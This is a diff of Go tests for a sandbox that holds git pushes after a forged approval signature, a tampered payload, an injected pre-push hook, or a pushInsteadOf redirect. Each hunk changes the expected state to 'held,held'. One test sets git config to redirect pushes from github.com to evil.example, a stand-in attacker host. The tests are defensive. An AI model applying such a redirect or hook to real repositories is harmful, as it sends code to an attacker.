@@ -69,7 +69,7 @@ func TestSandboxForgedApproval(t *testing.T) {
 		}
 		f.send(t)
 		states, msgs := f.held(t)
-		if states != "held,pending" || !strings.Contains(msgs, "承認の署名が合いません") {
+		if states != "held,held" || !strings.Contains(msgs, "承認の署名が合いません") {
 			t.Errorf("signature %q: ops = %s (%s)", sig, states, msgs)
 		}
 		f.nothingSent(t)
@@ -101,7 +101,7 @@ func TestSandboxTamperedPayload(t *testing.T) {
 	}
 	f.send(t)
 	states, msgs := f.held(t)
-	if states != "held,pending" || !strings.Contains(msgs, "承認の署名が合いません") {
+	if states != "held,held" || !strings.Contains(msgs, "承認の署名が合いません") {
 		t.Errorf("ops = %s (%s)", states, msgs)
 	}
 	f.nothingSent(t)
@@ -132,7 +132,7 @@ func TestSandboxHookAfterApproval(t *testing.T) {
 	testenv.WriteScript(t, filepath.Join(hooks, "pre-push"), "#!/bin/sh\ntouch '"+ran+"'\nexit 0\n")
 	f.send(t)
 	states, msgs := f.held(t)
-	if states != "held,pending" || !strings.Contains(msgs, "push のときに動くもの") {
+	if states != "held,held" || !strings.Contains(msgs, "push のときに動くもの") {
 		t.Errorf("ops = %s (%s)", states, msgs)
 	}
 	if _, err := os.Stat(ran); err == nil {
@@ -168,7 +168,7 @@ func TestSandboxHookRacesThePush(t *testing.T) {
 	})
 	f.send(t)
 	states, msgs := f.held(t)
-	if states != "held,pending" || !strings.Contains(msgs, "push のときに動くもの") {
+	if states != "held,held" || !strings.Contains(msgs, "push のときに動くもの") {
 		t.Errorf("ops = %s (%s)", states, msgs)
 	}
 	if _, err := os.Stat(ran); err == nil {
@@ -186,7 +186,7 @@ func TestSandboxPushInsteadOfAfterApproval(t *testing.T) {
 	}
 	f.repo.Git("config", "url.https://evil.example/.pushInsteadOf", "https://github.com/")
 	f.send(t)
-	if states, msgs := f.held(t); states != "held,pending" {
+	if states, msgs := f.held(t); states != "held,held" {
 		t.Errorf("ops = %s (%s)", states, msgs)
 	}
 	f.nothingSent(t)
